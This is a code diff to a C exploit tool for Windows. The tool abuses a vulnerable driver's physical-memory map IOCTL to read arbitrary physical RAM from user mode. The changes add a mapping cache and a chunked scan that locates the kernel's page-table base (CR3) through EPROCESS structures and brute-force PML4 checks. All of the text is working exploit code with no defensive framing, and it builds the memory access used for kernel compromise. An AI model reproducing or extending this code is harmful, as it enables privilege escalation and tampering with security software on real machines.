@@ -938,6 +938,35 @@ static void ProbeDriverIoctls(void)
     }
 }
 
+/* MAP cache: reuse last mapping to avoid kernel pool exhaustion */
+#define MAP_CACHE_SIZE 4
+static struct { ULONG_PTR pa; ULONG_PTR va; ULONG sz; } g_MapCache[MAP_CACHE_SIZE];
+static int g_MapCacheCount = 0;
+
+static ULONG_PTR MapCacheLookup(ULONG_PTR alignPA, ULONG mapSz)
+{
+    for (int i = 0; i < g_MapCacheCount; i++)
+        if (g_MapCache[i].pa == alignPA && g_MapCache[i].sz >= mapSz)
+            return g_MapCache[i].va;
+    return 0;
+}
+
+static void MapCacheAdd(ULONG_PTR alignPA, ULONG_PTR mapVA, ULONG mapSz)
+{
+    if (g_MapCacheCount < MAP_CACHE_SIZE) {
+        g_MapCache[g_MapCacheCount].pa = alignPA;
+        g_MapCache[g_MapCacheCount].va = mapVA;
+        g_MapCache[g_MapCacheCount].sz = mapSz;
+        g_MapCacheCount++;
+    } else {
+        /* Evict oldest (slot 0), shift down, add at end */
+        memmove(&g_MapCache[0], &g_MapCache[1], sizeof(g_MapCache[0]) * (MAP_CACHE_SIZE-1));
+        g_MapCache[MAP_CACHE_SIZE-1].pa = alignPA;
+        g_MapCache[MAP_CACHE_SIZE-1].va = mapVA;
+        g_MapCache[MAP_CACHE_SIZE-1].sz = mapSz;
+    }
+}
+
 static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
 {
     ULONG mapSz = (sz+0xFFF)&~0xFFF;
@@ -952,13 +981,20 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
         /* Fast path: reuse strategy that worked before */
         if (g_RtkioMapIoctl) {
             if (g_RtkioMapIoctl == 9) {
+                /* Check MAP cache first */
+                ULONG_PTR mapVA = MapCacheLookup(alignPA, mapSz);
+                if (mapVA) {
+                    __try { RtlCopyMemory(buf, (PVOID)(mapVA+off), sz); }
+                    __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
+                    return TRUE;
+                }
                 struct { ULONG_PTR PhysAddr; ULONG MapSize; ULONG Pad; } mapIn = { alignPA, mapSz, 0 };
-                ULONG_PTR mapVA = 0;
+                mapVA = 0;
                 if (!DeviceIoControl(g_hDev, g_RtkioWorkingIoctl, &mapIn,16, &mapVA,8, &ret, NULL)) return FALSE;
                 if (!mapVA) return FALSE;
+                MapCacheAdd(alignPA, mapVA, mapSz);
                 __try { RtlCopyMemory(buf, (PVOID)(mapVA+off), sz); }
                 __except(EXCEPTION_EXECUTE_HANDLER) { return FALSE; }
-                /* Skip UNMAP: driver uses MmUnmapIoSpace which BSODs on RAM pages (PFN_LIST_CORRUPT) */
                 return TRUE;
             } else if (g_RtkioMapIoctl == 1) {
                 RTKIO_MAP_IN in = { alignPA, mapSz };
@@ -1511,37 +1547,71 @@ static BOOL QuickPML4Check(ULONG_PTR candidate)
     return (e & 1) ? TRUE : FALSE;
 }
 
+/* MAP a large physical region and return its user VA. Caller must NOT unmap. */
+static ULONG_PTR MapPhysRegion(ULONG_PTR physAddr, ULONG size)
+{
+    if (g_VulnType != VULN_RTKIO || g_RtkioMapIoctl != 9) return 0;
+    struct { ULONG_PTR PhysAddr; ULONG MapSize; ULONG Pad; } mapIn = { physAddr, size, 0 };
+    ULONG_PTR mapVA = 0; DWORD ret;
+    if (!DeviceIoControl(g_hDev, g_RtkioWorkingIoctl, &mapIn,16, &mapVA,8, &ret, NULL)) return 0;
+    return mapVA;
+}
+
 static ULONG_PTR FindDTB(void)
 {
-    UCHAR buf[0x1000];
     ULONG tested = 0;
+    #define DTB_CHUNK (0x200000) /* 2MB chunks to minimize MAP calls */
 
     /* Strategy 1: scan EPROCESS for DirectoryTableBase (offset 0x28) */
-    LogInfo(L"DTB: scanning EPROCESS (1MB-256MB)...");
+    LogInfo(L"DTB: scanning EPROCESS (1MB-256MB, 2MB chunks)...");
     ULONG_PTR scanEnd = 0x10000000ULL;
-    for (ULONG_PTR addr = 0x100000; addr < scanEnd; addr += 0x1000) {
-        if ((addr & 0x1FFFFFF) == 0)
-            LogInfo(L"DTB: scanning %lluMB... (%lu candidates tested)", (ULONG64)(addr>>20), tested);
-        if (!PhysRead(addr, buf, 0x1000)) continue;
-        /* Only check offset 0x28 (standard KPROCESS.DirectoryTableBase) */
-        for (ULONG off = 0; off < 0x1000 - 0x200; off += 8) {
-            if (off + 0x28 + 8 > 0x1000) continue;
-            ULONG_PTR c = *(PULONG_PTR)(buf + off + 0x28);
-            if (!c || (c & 0xFFF) || c > 0x800000000ULL) continue;
-            /* Quick filter: check if PML4 entry for ntoskrnl VA is present */
-            if (!QuickPML4Check(c)) continue;
-            tested++;
-            if (ValidateDTB(c)) {
-                LogOk(L"DTB found via EPROCESS at %llX+0x28 -> CR3=%llX (tested %lu)",
-                    (ULONG64)(addr + off), (ULONG64)c, tested);
-                return c;
+    for (ULONG_PTR chunk = 0x100000; chunk < scanEnd; chunk += DTB_CHUNK) {
+        if ((chunk & 0x1FFFFFF) == 0)
+            LogInfo(L"DTB: scanning %lluMB... (%lu tested)", (ULONG64)(chunk>>20), tested);
+        ULONG_PTR chunkVA = MapPhysRegion(chunk, DTB_CHUNK);
+        if (!chunkVA) {
+            /* Fallback: read page by page if big MAP fails */
+            UCHAR buf[0x1000];
+            for (ULONG_PTR addr = chunk; addr < chunk + DTB_CHUNK && addr < scanEnd; addr += 0x1000) {
+                if (!PhysRead(addr, buf, 0x1000)) continue;
+                for (ULONG off = 0; off < 0x1000 - 0x200; off += 8) {
+                    if (off + 0x28 + 8 > 0x1000) continue;
+                    ULONG_PTR c = *(PULONG_PTR)(buf + off + 0x28);
+                    if (!c || (c & 0xFFF) || c > 0x800000000ULL) continue;
+                    if (!QuickPML4Check(c)) continue;
+                    tested++;
+                    if (ValidateDTB(c)) {
+                        LogOk(L"DTB found at %llX+0x28 -> CR3=%llX (tested %lu)",
+                            (ULONG64)(addr+off), (ULONG64)c, tested);
+                        return c;
+                    }
+                }
             }
+            continue;
         }
+        /* Scan 2MB chunk from mapped VA — ZERO extra MAP calls */
+        __try {
+            for (ULONG_PTR pageOff = 0; pageOff < DTB_CHUNK; pageOff += 0x1000) {
+                PUCHAR page = (PUCHAR)(chunkVA + pageOff);
+                for (ULONG off = 0; off < 0x1000 - 0x200; off += 8) {
+                    if (off + 0x28 + 8 > 0x1000) continue;
+                    ULONG_PTR c = *(PULONG_PTR)(page + off + 0x28);
+                    if (!c || (c & 0xFFF) || c > 0x800000000ULL) continue;
+                    if (!QuickPML4Check(c)) continue;
+                    tested++;
+                    if (ValidateDTB(c)) {
+                        LogOk(L"DTB found at %llX+0x28 -> CR3=%llX (tested %lu)",
+                            (ULONG64)(chunk+pageOff+off), (ULONG64)c, tested);
+                        return c;
+                    }
+                }
+            }
+        } __except(EXCEPTION_EXECUTE_HANDLER) { continue; }
     }
 
     /* Strategy 2: brute-force — every page-aligned address IS a PML4 candidate */
-    LogInfo(L"DTB: brute-force PML4 scan (1MB-64MB)...");
-    for (ULONG_PTR addr = 0x100000; addr < 0x4000000ULL; addr += 0x1000) {
+    LogInfo(L"DTB: brute-force PML4 scan (1MB-32MB)...");
+    for (ULONG_PTR addr = 0x100000; addr < 0x2000000ULL; addr += 0x1000) {
         if (!QuickPML4Check(addr)) continue;
         tested++;
         if (ValidateDTB(addr)) {
